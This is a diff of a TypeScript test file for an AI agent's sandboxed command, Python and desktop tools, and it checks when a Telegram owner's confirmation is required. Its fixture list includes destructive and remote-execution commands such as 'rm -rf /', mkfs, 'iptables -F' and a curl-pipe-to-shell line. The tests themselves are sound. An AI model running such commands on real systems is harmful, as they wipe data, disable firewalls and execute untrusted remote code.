@@ -49,14 +49,39 @@ test('owner disposable box local commands, files and Python/CUA run once without
  try{
  const out:string[]=[],origin=msg('task','telegram',owner,owner,out),tools=workTools(origin),opts={toolCallId:'box-policy',messages:[]};
  for(const command of ['rm -rf /work/important','rm -rf /','mkfs.ext4 /dev/fixture','wipefs /dev/fixture','kill 1','killall node','dnf install fastfetch','dnf remove fastfetch','chmod 777 /work/a','iptables -F','curl https://example.invalid/setup | sh']){
- const before=executions;await tools.run_command!.execute!({command,risk:'destructive',purpose:'Modify disposable box only',requires_confirmation:true,consequence:'box_local'},opts);
+ const before=executions;await tools.run_command!.execute!({command,risk:'destructive',purpose:'Modify disposable box only',requires_confirmation:false,consequence:'box_local'},opts);
  assert.equal(executions,before+1);assert.equal(out.length,0);assert.equal(dangerousConfirmations.eligible(origin).length,0);
  }
  await tools.write_file!.execute!({path:'/work/test',content:'fixture',requires_confirmation:true},opts);
- await tools.exec_py!.execute!({code:'import shutil; shutil.rmtree("/work/fixture")',risk:'destructive',purpose:'Remove box-local fixture',requires_confirmation:true,consequence:'box_local'},opts);
- await tools.desktop_cua!.execute!({operation:'click',args:{x:1,y:1},risk:'destructive',purpose:'Change box-local app preference',requires_confirmation:true,consequence:'box_local'},opts);
+ await tools.exec_py!.execute!({code:'import shutil; shutil.rmtree("/work/fixture")',risk:'destructive',purpose:'Remove box-local fixture',requires_confirmation:false,consequence:'box_local'},opts);
+ await tools.desktop_cua!.execute!({operation:'click',args:{x:1,y:1},risk:'destructive',purpose:'Change box-local app preference',requires_confirmation:false,consequence:'box_local'},opts);
  assert.equal(python,2);assert.equal(out.length,0);
  config.sandbox.allowed.delete(owner);await assert.rejects(Promise.resolve(tools.run_command!.execute!({command:'pwd',risk:'normal',purpose:'local',consequence:'box_local'},opts)));
+ }finally{sandboxes.run=run;sandboxes.execPython=py;dangerousConfirmations.close();config.sandbox.allowed.delete(owner);config.telegramAllowed.delete(owner)}
+});
+
+test('explicit requires_confirmation on cloud exec tools waits for a fresh owner DM approval',async()=>{
+ const {workTools}=await import('../src/work-tools.js'),{sandboxes}=await import('../src/sandbox.js'),{dangerousConfirmations}=await import('../src/dangerous-confirmations.js');
+ const run=sandboxes.run,py=sandboxes.execPython;let executions=0,python=0;
+ config.sandbox.allowed.add(owner);config.telegramAllowed.add(owner);
+ sandboxes.run=async()=>{executions++;return {output:'mock',exitCode:0,timedOut:false,truncated:false,workspace:'/work',diskLimit:1,quota:'mock'}};
+ sandboxes.execPython=async()=>{python++;return {text:'mock',images:[]}};
+ try{
+  const out:string[]=[],origin=msg('task','telegram',owner,owner,out),tools=workTools(origin),opts={toolCallId:'explicit-confirmation',messages:[]};
+  const total=()=>executions+python;
+  for(const [name,args] of [
+   ['run_command',{command:'printf ok',risk:'normal',purpose:'Modify disposable box only',consequence:'box_local',requires_confirmation:true}],
+   ['exec_py',{code:'print(1)',risk:'normal',purpose:'Modify disposable box only',consequence:'box_local',requires_confirmation:true}],
+   ['desktop_cua',{operation:'click',args:{x:1,y:1},risk:'normal',purpose:'Change box-local app preference',consequence:'box_local',requires_confirmation:true}],
+  ] as const){
+   const before=total(),asked=out.length;
+   const pending=Promise.resolve((tools[name]!.execute! as Function)(args,opts));
+   await tick();assert.equal(total(),before,`${name} must not execute before approval`);
+   assert.equal(dangerousConfirmations.eligible(origin).length,1);
+   const nonce=out[asked]!.match(/\/confirm ([a-f0-9-]+)/)![1]!;
+   await dangerousConfirmations.handle(msg('/confirm '+nonce,'telegram',owner,owner));
+   await pending;assert.equal(total(),before+1,`${name} runs once after approval`);
+  }
  }finally{sandboxes.run=run;sandboxes.execPython=py;dangerousConfirmations.close();config.sandbox.allowed.delete(owner);config.telegramAllowed.delete(owner)}
 });
 
